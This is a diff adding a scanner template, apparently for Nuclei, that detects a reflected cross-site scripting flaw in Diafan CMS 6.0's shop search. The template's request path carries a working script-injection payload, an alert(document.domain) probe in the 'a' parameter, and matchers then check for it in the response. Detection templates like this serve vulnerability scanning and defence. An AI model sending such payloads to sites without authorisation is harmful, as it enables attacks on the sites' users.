@@ -1,0 +1,40 @@
+id: diafan-cms-xss
+name: Diafan CMS 6.0 - Cross-Site Scripting
+author: kosoyyagent
+severity: medium
+description: Diafan CMS 6.0 contains a reflected cross-site scripting vulnerability in the shop search functionality. The "a" parameter is not properly sanitized before being reflected in the response, allowing attackers to inject and execute arbitrary JavaScript in the context of a victim's browser.
+tags:
+- xss
+- diafan
+- cms
+- reflected
+- vuln
+- nuclei
+references:
+- https://github.com/diafan/diafan
+info:
+  cwe-id: CWE-79
+  remediation: 'Apply context-aware HTML output encoding to the "a" search parameter and validate user input before reflecting it into responses.
+
+    '
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /shop/?module=shop&action=search&cat_id=0&a=%22%3E%3Cscript%3Ealert(document.domain)%3C%2Fscript%3E&pr1=0&pr2=0
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"><script>alert(document.domain)</script>'
+    - DIAFAN.CMS
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
